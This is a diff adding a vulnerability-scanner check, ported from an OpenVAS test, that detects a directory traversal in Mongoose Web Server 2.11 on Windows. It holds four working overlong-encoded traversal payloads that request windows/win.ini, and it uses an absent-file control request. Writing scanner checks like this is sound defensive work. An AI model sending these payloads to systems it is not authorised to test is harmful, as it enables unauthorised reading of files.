@@ -1,0 +1,93 @@
+# Mongoose Web Server <= 2.11 (Windows) — directory traversal with overlong-encoded sequences (no CVE)
+#
+# The server decodes overlong UTF-8 forms of "." and "\" (%c0%2e, %c0%5c) after its traversal check, so
+# /%c0%2e%c0%2e/%c0%2e%c0%2e/windows/win.ini reads files outside the document root.
+#
+# Detection (QoD 75, category file-read): four verbatim HTTP/1.0 GET forms (tcp_connect, so the encodings go out
+# untouched) climb with "/", "\", "%5c" and "%c0%5c" separators and ask for windows/win.ini; the reply must hold
+# "[fonts]". Control: the same form for an absent file must NOT, so a server that answers every request with a file
+# is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_mongoose_web_server_mult_dir_traversal_vuln.nasl (GPL-2.0-only).
+# Improvement: absent-file control request.
+uid: 886765fb-d1ca-4449-b175-4421966ace6e
+name: "Mongoose Web Server directory traversal"
+description: |
+  Mongoose Web Server 2.11 on Windows accepts overlong-encoded dot and backslash sequences in the request path
+  and resolves them after its traversal check, so a remote attacker can read files outside the document root.
+
+  The test sends four encodings of a traversal to windows/win.ini and reports the server when the file content
+  comes back, while the same request for an absent file returns none. Only a world-readable file is read; nothing
+  is changed on the target.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [mongoose, directory-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ab: "noctis-absent-" + rand_hex(5) + ".ini" }
+    store_as: g
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: pre
+      over:
+        - "/%c0%2e%c0%2e/%c0%2e%c0%2e/%c0%2e%c0%2e/windows/"
+        - "/%c0%2e%c0%2e\\%c0%2e%c0%2e\\%c0%2e%c0%2e\\windows\\"
+        - "/%c0%2e%c0%2e%5c%c0%2e%c0%2e%5c%c0%2e%c0%2e%5cwindows%5c"
+        - "/%c0%2e%c0%2e%c0%5c%c0%2e%c0%2e%c0%5c%c0%2e%c0%2e%c0%5cwindows%c0%5c"
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{pre}}win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: p
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{pre}}{{g.ab}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true"
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let hit_p = pb.starts_with("HTTP/1.") && pb.contains("[fonts]");
+      let ctl_dirty = cb.contains("[fonts]");
+      #{ hit: hit_p && c.connected == true && !ctl_dirty }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "Mongoose Web Server directory traversal"
+        description: "An overlong-encoded traversal in the request path returned the content of windows/win.ini, while the same request for an absent file returned none."
+        remediation: "Upgrade Mongoose to a release that rejects overlong-encoded path sequences and do not expose the server to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{pre}}win.ini returned the file content"
+      stop: true
